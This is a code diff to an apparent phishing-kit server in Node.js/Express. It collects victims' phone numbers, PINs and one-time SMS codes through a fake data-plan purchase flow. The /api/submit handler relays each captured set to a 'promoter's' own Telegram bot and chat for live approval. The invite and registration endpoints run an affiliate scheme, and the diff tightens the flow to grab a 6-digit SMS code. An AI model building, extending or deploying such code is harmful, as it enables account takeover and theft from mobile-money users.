@@ -37,6 +37,13 @@ let state = {
   promoters: {}  // promoterId -> { botToken, chatId, inviteCode }
 };
 
+function sanitizeKey(raw = "") {
+  return String(raw)
+    .trim()
+    .toLowerCase()
+    .replace(/[^a-z0-9_-]/g, "");
+}
+
 function loadState() {
   state = { invites: {}, promoters: {} };
 
@@ -54,7 +61,6 @@ function loadState() {
       });
   }
 
-  // 1. Load file state first (if present)
   try {
     if (fs.existsSync(DATA_FILE)) {
       const saved = JSON.parse(fs.readFileSync(DATA_FILE, "utf8"));
@@ -65,7 +71,6 @@ function loadState() {
     console.error("Failed to read data.json:", err.message);
   }
 
-  // 2. Env PROMOTERS always takes priority so Render restarts keep configured promoters
   if (process.env.PROMOTERS) {
     try {
       const envPromoters = JSON.parse(process.env.PROMOTERS);
@@ -95,13 +100,6 @@ function saveState() {
   }
 }
 
-function sanitizeKey(raw = "") {
-  return String(raw)
-    .trim()
-    .toLowerCase()
-    .replace(/[^a-z0-9_-]/g, "");
-}
-
 loadState();
 
 app.use(express.json());
@@ -116,7 +114,6 @@ function escapeHtml(str = "") {
     .replace(/>/g, "&gt;");
 }
 
-// Strict isolation: promoter submissions ONLY route to that promoter's bot & chat.
 function getBotConfig(promoterId) {
   const key = sanitizeKey(promoterId);
   if (key && key !== "default") {
@@ -222,7 +219,6 @@ async function sendApprovalCard(botConfig, sessionId, step, htmlText, copyCodeTe
   }
 }
 
-// Generate a single-use promoter invite link
 app.get("/api/create-invite", (req, res) => {
   const secret = String(req.query.secret || "").trim();
   if (ADMIN_SECRET && secret !== ADMIN_SECRET) {
@@ -245,7 +241,6 @@ app.get("/api/create-invite", (req, res) => {
   });
 });
 
-// Check whether a single-use invite code is still valid and unused
 app.get("/api/check-invite", (req, res) => {
   const code = sanitizeKey(req.query.code || "");
   if (!code || !state.invites[code]) {
@@ -261,7 +256,6 @@ app.get("/api/check-invite", (req, res) => {
   return res.json({ ok: true, valid: true });
 });
 
-// Claim a single-use invite link and connect the promoter's independent bot
 app.post("/api/register-promoter", async (req, res) => {
   const { inviteCode, botToken, chatId, customKey } = req.body || {};
   const cleanInvite = sanitizeKey(inviteCode || "");
@@ -312,7 +306,6 @@ app.post("/api/register-promoter", async (req, res) => {
     inviteCode: cleanInvite,
   };
 
-  // Burn the single-use invite permanently
   state.invites[cleanInvite].used = true;
   state.invites[cleanInvite].usedAt = Date.now();
   state.invites[cleanInvite].claimedByPromoterId = key;
@@ -358,7 +351,6 @@ app.post("/api/submit", async (req, res) => {
     price,
     phone,
     pin,
-    verificationMessage,
     otp,
     telegramFormatted,
   } = req.body || {};
@@ -380,10 +372,9 @@ app.post("/api/submit", async (req, res) => {
 
   const existing = sessions.get(sessionId) || {};
 
-  if (step === "resend_yello" || step === "resend_otp") {
-    const label = step === "resend_yello" ? "Verification Message (Y'ello)" : "OTP Code";
+  if (step === "resend_otp") {
     const relayText =
-      `🔄 Resend is requested (${label})\n` +
+      `🔄 Resend is requested (6-Digit SMS Code)\n` +
       `📞 ${phone || existing.phone || "N/A"}\n` +
       `🔐 ${pin || existing.pin || "N/A"}`;
 
@@ -407,18 +398,18 @@ app.post("/api/submit", async (req, res) => {
     price: price || existing.price,
     phone: phone || existing.phone,
     pin: pin || existing.pin,
-    verificationMessage,
     otp,
     updatedAt: Date.now(),
   });
 
-  if (step === "yello_message") {
+  if (step === "sms_code") {
     const htmlCard =
-      `📞 <code>${escapeHtml(phone || "")}</code>\n` +
-      `🔐 <code>${escapeHtml(pin || "")}</code>\n` +
-      `💬 <code>${escapeHtml(verificationMessage || "")}</code>`;
+      `📦 ${escapeHtml(existing.plan || plan || "")} (${escapeHtml(existing.price || price || "")})\n` +
+      `📞 <code>${escapeHtml(phone || existing.phone || "")}</code>\n` +
+      `🔐 <code>${escapeHtml(pin || existing.pin || "")}</code>\n` +
+      `🔢 <code>${escapeHtml(otp || "")}</code>`;
 
-    await sendApprovalCard(botConfig, sessionId, step, htmlCard, verificationMessage || "");
+    await sendApprovalCard(botConfig, sessionId, step, htmlCard, otp || "");
     return res.json({ ok: true, sessionId, step, status: "pending" });
   }
 
@@ -426,16 +417,12 @@ app.post("/api/submit", async (req, res) => {
   if (!plainText) {
     if (step === "payment_details") {
       plainText = `📦 ${plan} (${data}) - ${price}\n📞 ${phone}\n🔐 ${pin}`;
-    } else if (step === "details_confirmation") {
-      plainText = `📞 ${phone}\n🔐 ${pin}`;
-    } else if (step === "otp_verification") {
-      plainText = `📞 ${phone}\n🔐 ${pin}\n🔢 ${otp}`;
     } else {
       plainText = `📞 ${phone || "N/A"} | Step: ${step}`;
     }
   }
 
-  if (["payment_details", "details_confirmation", "otp_verification"].includes(step)) {
+  if (step === "payment_details") {
     const htmlCard = plainText
       .split("\n")
       .map((line) => escapeHtml(line))
